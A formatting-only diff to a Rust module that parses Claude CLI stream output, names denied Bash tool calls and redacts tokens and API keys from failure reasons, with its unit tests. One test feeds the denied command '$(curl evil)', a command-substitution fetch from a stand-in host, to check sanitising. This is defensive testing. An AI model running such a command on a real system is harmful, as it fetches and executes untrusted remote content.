@@ -46,21 +46,12 @@ fn denied_tool(denial: &Value) -> String {
             command
                 .split_whitespace()
                 .take(2)
-                .map(|word| {
-                    word.chars()
-                        .filter(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '.' | '-'))
-                        .take(24)
-                        .collect::<String>()
-                })
+                .map(|word| word.chars().filter(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '.' | '-')).take(24).collect::<String>())
                 .filter(|word| !word.is_empty())
                 .collect()
         })
         .unwrap_or_default();
-    if words.is_empty() {
-        name
-    } else {
-        format!("Bash({})", words.join(" "))
-    }
+    if words.is_empty() { name } else { format!("Bash({})", words.join(" ")) }
 }
 
 /// Parses the stream: one JSON object per line, unparseable lines skipped.
@@ -70,10 +61,7 @@ pub fn parse_stream(output: &str) -> Result<StreamResult, String> {
     let mut init_model: Option<String> = None;
     let mut utilization: Option<f64> = None;
 
-    for event in output
-        .lines()
-        .filter_map(|line| serde_json::from_str::<Value>(line).ok())
-    {
+    for event in output.lines().filter_map(|line| serde_json::from_str::<Value>(line).ok()) {
         match event.get("type").and_then(Value::as_str) {
             Some("result") => result_event = Some(event),
             Some("system") if event.get("subtype").and_then(Value::as_str) == Some("init") => {
@@ -89,38 +77,19 @@ pub fn parse_stream(output: &str) -> Result<StreamResult, String> {
     }
 
     let event = result_event.ok_or_else(|| "no result event".to_string())?;
-    let result = event.get("structured_output").cloned().or_else(|| {
-        event
-            .get("result")
-            .and_then(Value::as_str)
-            .and_then(|text| serde_json::from_str(text).ok())
-    });
+    let result =
+        event.get("structured_output").cloned().or_else(|| event.get("result").and_then(Value::as_str).and_then(|text| serde_json::from_str(text).ok()));
     let text = string_at(&event, "result").filter(|t| !t.trim().is_empty());
-    let permission_denials = event
-        .get("permission_denials")
-        .and_then(Value::as_array)
-        .map(|all| all.iter().map(denied_tool).collect())
-        .unwrap_or_default();
-    let model = event
-        .get("modelUsage")
-        .and_then(Value::as_object)
-        .and_then(|m| m.keys().next().cloned())
-        .or(init_model);
-    let usage = event.get("usage").and_then(|u| {
-        Some(Usage {
-            input_tokens: u.get("input_tokens")?.as_u64()?,
-            output_tokens: u.get("output_tokens")?.as_u64()?,
-        })
-    });
+    let permission_denials = event.get("permission_denials").and_then(Value::as_array).map(|all| all.iter().map(denied_tool).collect()).unwrap_or_default();
+    let model = event.get("modelUsage").and_then(Value::as_object).and_then(|m| m.keys().next().cloned()).or(init_model);
+    let usage =
+        event.get("usage").and_then(|u| Some(Usage { input_tokens: u.get("input_tokens")?.as_u64()?, output_tokens: u.get("output_tokens")?.as_u64()? }));
 
     Ok(StreamResult {
         result,
         text,
         // Fail closed: a result that does not say is not a success.
-        is_error: event
-            .get("is_error")
-            .and_then(Value::as_bool)
-            .unwrap_or(true),
+        is_error: event.get("is_error").and_then(Value::as_bool).unwrap_or(true),
         permission_denials,
         rate_limit_utilization: utilization,
         model,
@@ -135,13 +104,7 @@ fn string_at(v: &Value, key: &str) -> Option<String> {
 /// The highest utilization among the windows of a rate-limit event: the one
 /// closest to its limit is the binding one.
 fn max_utilization(event: &Value) -> Option<f64> {
-    event
-        .get("rate_limit_info")?
-        .get("unifiedWindows")?
-        .as_object()?
-        .values()
-        .filter_map(|w| w.get("utilization")?.as_f64())
-        .reduce(f64::max)
+    event.get("rate_limit_info")?.get("unifiedWindows")?.as_object()?.values().filter_map(|w| w.get("utilization")?.as_f64()).reduce(f64::max)
 }
 
 /// Decides how a run ended. Only shapes seen in captured streams are
@@ -162,23 +125,14 @@ pub fn classify_redacting(exit_code: i32, output: &str, secrets: &[String]) -> O
     let parsed = match parse_stream(output) {
         Ok(p) => p,
         Err(e) => {
-            return failed(
-                format!("{e} (exit {exit_code}): {}", first_line(output)),
-                secrets,
-            );
+            return failed(format!("{e} (exit {exit_code}): {}", first_line(output)), secrets);
         }
     };
     if parsed.is_error && result_event_api_error(output).as_deref() == Some("no_credential") {
         return Outcome::LoginError;
     }
     if parsed.is_error {
-        return failed(
-            format!(
-                "Claude reported an error (exit {exit_code}): {}",
-                result_event_text(output)
-            ),
-            secrets,
-        );
+        return failed(format!("Claude reported an error (exit {exit_code}): {}", result_event_text(output)), secrets);
     }
     if exit_code != 0 {
         return failed(format!("Claude exited with code {exit_code}"), secrets);
@@ -187,10 +141,7 @@ pub fn classify_redacting(exit_code: i32, output: &str, secrets: &[String]) -> O
 }
 
 fn last_result_event(output: &str) -> Option<Value> {
-    output
-        .lines()
-        .filter_map(|l| serde_json::from_str::<Value>(l).ok())
-        .rfind(|e| e.get("type").and_then(Value::as_str) == Some("result"))
+    output.lines().filter_map(|l| serde_json::from_str::<Value>(l).ok()).rfind(|e| e.get("type").and_then(Value::as_str) == Some("result"))
 }
 
 fn result_event_api_error(output: &str) -> Option<String> {
@@ -198,9 +149,7 @@ fn result_event_api_error(output: &str) -> Option<String> {
 }
 
 fn result_event_text(output: &str) -> String {
-    last_result_event(output)
-        .and_then(|e| string_at(&e, "result"))
-        .unwrap_or_default()
+    last_result_event(output).and_then(|e| string_at(&e, "result")).unwrap_or_default()
 }
 
 fn first_line(output: &str) -> &str {
@@ -208,24 +157,13 @@ fn first_line(output: &str) -> &str {
 }
 
 fn failed(reason: String, secrets: &[String]) -> Outcome {
-    Outcome::Failed {
-        reason: sanitise(&reason, secrets),
-    }
+    Outcome::Failed { reason: sanitise(&reason, secrets) }
 }
 
 const REDACTED: &str = "[redacted]";
 
 /// Words that announce a secret value right after them.
-const SECRET_KEYWORDS: [&str; 8] = [
-    "bearer",
-    "basic",
-    "token",
-    "api_key",
-    "apikey",
-    "api-key",
-    "x-api-key",
-    "authorization",
-];
+const SECRET_KEYWORDS: [&str; 8] = ["bearer", "basic", "token", "api_key", "apikey", "api-key", "x-api-key", "authorization"];
 
 fn is_token_char(c: char) -> bool {
     c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-')
@@ -240,18 +178,13 @@ fn is_separator(c: char) -> bool {
 /// key anywhere in it, or a long mix of letters and digits.
 fn looks_secret(run: &str) -> bool {
     let sk_key = run.find("sk-").is_some_and(|i| run.len() - i - 3 >= 8);
-    let long_mixed = run.len() >= 32
-        && run.chars().any(|c| c.is_ascii_alphabetic())
-        && run.chars().any(|c| c.is_ascii_digit());
+    let long_mixed = run.len() >= 32 && run.chars().any(|c| c.is_ascii_alphabetic()) && run.chars().any(|c| c.is_ascii_digit());
     sk_key || long_mixed
 }
 
 /// Redacts secrets, then trims to the reason limit (see [`redact`]).
 pub fn sanitise(text: &str, secrets: &[String]) -> String {
-    redact(text, secrets)
-        .chars()
-        .take(REASON_MAX_CHARS)
-        .collect()
+    redact(text, secrets).chars().take(REASON_MAX_CHARS).collect()
 }
 
 /// Redacts secrets and keeps the whole text. Known secret values are
@@ -311,23 +244,14 @@ mod tests {
         assert_eq!(r.result, Some(serde_json::json!({"word": "ready"})));
         assert!(!r.is_error);
         assert_eq!(r.model.as_deref(), Some("claude-opus-5-5"));
-        assert_eq!(
-            r.usage,
-            Some(Usage {
-                input_tokens: 2,
-                output_tokens: 52
-            })
-        );
+        assert_eq!(r.usage, Some(Usage { input_tokens: 2, output_tokens: 52 }));
         assert_eq!(classify(0, STRUCTURED), Outcome::Succeeded);
     }
 
     #[test]
     fn the_result_text_is_parsed_as_json_without_structured_output() {
         let out = r#"{"type":"result","is_error":false,"result":"{\"a\":1}"}"#;
-        assert_eq!(
-            parse_stream(out).unwrap().result,
-            Some(serde_json::json!({"a": 1}))
-        );
+        assert_eq!(parse_stream(out).unwrap().result, Some(serde_json::json!({"a": 1})));
         let plain = r#"{"type":"result","is_error":false,"result":"just words"}"#;
         assert_eq!(parse_stream(plain).unwrap().result, None);
     }
@@ -335,10 +259,7 @@ mod tests {
     #[test]
     fn the_result_text_is_kept_when_there_is_one() {
         let out = r###"{"type":"result","is_error":false,"result":"## Change\nx"}"###;
-        assert_eq!(
-            parse_stream(out).unwrap().text.as_deref(),
-            Some("## Change\nx")
-        );
+        assert_eq!(parse_stream(out).unwrap().text.as_deref(), Some("## Change\nx"));
     }
 
     #[test]
@@ -360,24 +281,12 @@ mod tests {
             )
         };
         let denied = |input: &str| parse_stream(&stream(input)).unwrap().permission_denials;
-        assert_eq!(
-            denied(r#"{"command":"grep -rn secret-token src"}"#),
-            vec!["Bash(grep -rn)".to_string()]
-        );
-        assert_eq!(
-            denied(r#"{"command":"cd /x && ls"}"#),
-            vec!["Bash(cd x)".to_string()]
-        );
-        assert_eq!(
-            denied(r#"{"command":"$(curl evil)"}"#),
-            vec!["Bash(curl evil)".to_string()]
-        );
+        assert_eq!(denied(r#"{"command":"grep -rn secret-token src"}"#), vec!["Bash(grep -rn)".to_string()]);
+        assert_eq!(denied(r#"{"command":"cd /x && ls"}"#), vec!["Bash(cd x)".to_string()]);
+        assert_eq!(denied(r#"{"command":"$(curl evil)"}"#), vec!["Bash(curl evil)".to_string()]);
         assert_eq!(denied(r#"{}"#), vec!["Bash".to_string()]);
         assert_eq!(denied(r#"{"command":"   "}"#), vec!["Bash".to_string()]);
-        assert_eq!(
-            denied(&format!(r#"{{"command":"{}"}}"#, "a".repeat(80))),
-            vec![format!("Bash({})", "a".repeat(24))]
-        );
+        assert_eq!(denied(&format!(r#"{{"command":"{}"}}"#, "a".repeat(80))), vec![format!("Bash({})", "a".repeat(24))]);
     }
 
     #[test]
@@ -420,38 +329,23 @@ mod tests {
     #[test]
     fn a_login_error_and_a_limit_are_never_guessed_from_free_text() {
         // No limit shape has been captured, so none is recognised.
-        for text in [
-            "You have hit your usage limit",
-            "rate limit reached, resets at 5pm",
-            "Not logged in",
-        ] {
+        for text in ["You have hit your usage limit", "rate limit reached, resets at 5pm", "Not logged in"] {
             let out = format!(r#"{{"type":"result","is_error":true,"result":"{text}"}}"#);
-            assert!(
-                matches!(classify(1, &out), Outcome::Failed { .. }),
-                "{text}"
-            );
-            assert!(
-                matches!(classify(1, text), Outcome::Failed { .. }),
-                "{text}"
-            );
+            assert!(matches!(classify(1, &out), Outcome::Failed { .. }), "{text}");
+            assert!(matches!(classify(1, text), Outcome::Failed { .. }), "{text}");
         }
     }
 
     #[test]
     fn the_reason_is_trimmed_and_carries_no_bearer_token() {
         let long = "x".repeat(500);
-        let out = format!(
-            r#"{{"type":"result","is_error":true,"result":"Bearer abc.DEF-123 sk-ant-oat01-SECRETVALUE {long}"}}"#
-        );
+        let out = format!(r#"{{"type":"result","is_error":true,"result":"Bearer abc.DEF-123 sk-ant-oat01-SECRETVALUE {long}"}}"#);
         let reason = failed_reason(classify(1, &out));
         assert!(reason.chars().count() <= 200);
         assert!(!reason.contains("abc.DEF-123"));
         assert!(!reason.contains("SECRETVALUE"));
         assert!(!reason.contains("sk-ant"));
-        let raw = failed_reason(classify(
-            1,
-            "Authorization: Bearer tok123456 sk-abcdef123456",
-        ));
+        let raw = failed_reason(classify(1, "Authorization: Bearer tok123456 sk-abcdef123456"));
         assert!(!raw.contains("tok123456") && !raw.contains("abcdef123456"));
     }
 
@@ -487,10 +381,7 @@ mod tests {
             ("token plainsecret5", "plainsecret5"),
             ("failed:sk-ant-oat01-MIDWORD6 end", "MIDWORD6"),
             ("xsk-abcdefghij7", "abcdefghij7"),
-            (
-                "leaked 0123456789abcdefghijklmnopqrstuvwxyz0123 here",
-                "0123456789abcdefghijklmnopqrstuvwxyz0123",
-            ),
+            ("leaked 0123456789abcdefghijklmnopqrstuvwxyz0123 here", "0123456789abcdefghijklmnopqrstuvwxyz0123"),
         ];
         for (text, secret) in cases {
             assert!(!reason_of(text).contains(secret), "{text}");
@@ -509,12 +400,8 @@ mod tests {
 
     #[test]
     fn a_normal_sentence_is_left_intact() {
-        let out =
-            r#"{"type":"result","is_error":true,"result":"The build failed on step 3 of 7."}"#;
-        assert_eq!(
-            reason_of(out),
-            "Claude reported an error (exit 1): The build failed on step 3 of 7."
-        );
+        let out = r#"{"type":"result","is_error":true,"result":"The build failed on step 3 of 7."}"#;
+        assert_eq!(reason_of(out), "Claude reported an error (exit 1): The build failed on step 3 of 7.");
     }
 
     #[test]
